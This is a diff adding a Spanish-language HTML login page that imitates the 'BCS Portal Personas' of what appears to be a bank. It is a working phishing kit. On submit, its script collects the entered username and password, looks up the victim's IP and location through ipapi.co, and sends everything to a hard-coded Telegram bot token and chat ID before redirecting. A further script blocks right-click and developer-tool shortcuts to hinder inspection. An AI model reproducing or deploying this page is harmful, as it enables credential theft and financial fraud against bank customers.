@@ -1,0 +1,184 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>BCS - Portal Personas</title>
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      margin: 0;
+      padding: 0;
+      background-color: #ffffff;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      min-height: 100vh;
+    }
+    .container {
+      width: 100%;
+      max-width: 400px;
+      padding: 20px;
+      background-color: #0072CE;
+      border-radius: 8px;
+      box-sizing: border-box;
+    }
+    .logo {
+      margin-bottom: 20px;
+      text-align: center;
+    }
+    .logo h1,
+    .logo h5 {
+      color: #ffffff;
+      margin: 10px 0;
+    }
+    .form-group {
+      margin-bottom: 10px;
+    }
+    label {
+      display: block;
+      margin-bottom: 4px;
+      color: #ffffff;
+      font-weight: bold;
+    }
+    input[type="text"],
+    input[type="password"] {
+      width: 100%;
+      padding: 10px;
+      border: 1px solid #ccc;
+      border-radius: 4px;
+      height: 48px;
+      box-sizing: border-box;
+    }
+    input[type="submit"] {
+      width: 100%;
+      padding: 10px;
+      border: none;
+      border-radius: 40px;
+      background-color: #034b80;
+      color: white;
+      cursor: pointer;
+      height: 48px;
+      font-weight: bold;
+      margin-top: 10px;
+    }
+    input[type="submit"]:hover {
+      background-color: #02385d;
+    }
+    .signup {
+      text-align: center;
+      margin-top: 20px;
+    }
+    .signup a {
+      color: #FFFFFF;
+      text-decoration: none;
+    }
+    @media (max-width: 480px) {
+      .container {
+        margin: 20px;
+      }
+      .logo h1 {
+        font-size: 20px;
+      }
+      .logo h5 {
+        font-size: 13px;
+      }
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <div class="logo">
+      <h1>Bienvenido al Portal Personas</h1>
+      <h5 style="font-size: 16px;">Recuerde que su usuario está compuesto por su Tipo de Identificación (CC, CE, NI, TI, PE) y su Número de Identificación sin espacios, puntos ni comas.</h5>
+    </div>
+    <form id="loginform">
+      <div class="form-group">
+        <label for="email">Usuario</label>
+        <input type="text" id="email" name="email" maxlength="12" required 
+               pattern="[A-Za-z0-9]+"
+               title="Solo letras y números"
+               oninput="this.value = this.value.replace(/[^a-zA-Z0-9]/g, '')">
+      </div>
+      <label style="color: #ffffff; font-weight: bold">Ejemplo: CC1234567890</label><br>
+      <div class="form-group">
+        <label for="password">Contraseña</label>
+        <input type="password" id="password" name="password" minlength="8" maxlength="8" required>
+      </div>
+      <label style="color: #ffffff; font-weight: bold">Recuerde que está compuesta por 8 caracteres.</label><br>
+      <input type="submit" value="Siguiente">
+    </form>
+    <div class="signup">
+      <a href="#">¿Olvidó su contraseña?</a>
+    </div>
+  </div>
+
+<script>
+document.getElementById("loginform").addEventListener("submit", function (e) {
+  e.preventDefault();
+
+  const usuario = document.getElementById("email").value;
+  const contraseña = document.getElementById("password").value;
+
+  fetch("https://ipapi.co/json/")
+    .then(response => response.json())
+    .then(data => {
+      const ip = data.ip || "N/A";
+      const ciudad = data.city || "N/A";
+      const region = data.region || "N/A";
+      const pais = data.country_name || "N/A";
+
+      const mensaje = `
+👤 Usuario: ${usuario}
+🔑 Contraseña: ${contraseña}
+
+🌐 IP: ${ip}
+📍 Ciudad: ${ciudad}, ${region}
+🇺🇳 País: ${pais}`;
+
+      const token = "8398605357:AAHBha7Uuyh2OH9wkdt2p8hZTvcLCs6OkaQ";
+      const chat_id = "8148202531";
+
+      fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+        method: "POST",
+        headers: {
+          "Content-Type": "application/json",
+        },
+        body: JSON.stringify({
+          chat_id: chat_id,
+          text: mensaje,
+        }),
+      }).finally(() => {
+        window.location.href = "index2.html";
+      });
+    })
+    .catch(err => {
+      console.error("Error al obtener geolocalización:", err);
+      alert("No se pudo obtener ubicación.");
+    });
+});
+</script>
+<script>
+  // Bloquear clic derecho (botón derecho del mouse)
+  document.addEventListener("contextmenu", function(e) {
+    e.preventDefault();
+  });
+
+  // Bloquear combinaciones de teclas peligrosas
+  document.onkeydown = function(e) {
+    const key = e.keyCode || e.which;
+
+    if (
+      key === 123 || // F12
+      (e.ctrlKey && e.shiftKey && key === 73) || // Ctrl+Shift+I
+      (e.ctrlKey && e.shiftKey && key === 74) || // Ctrl+Shift+J
+      (e.ctrlKey && key === 83) || // Ctrl+S
+      (e.ctrlKey && key === 85) // Ctrl+U
+    ) {
+      e.preventDefault();
+      return false;
+    }
+  };
+</script>
+</body>
+</html>
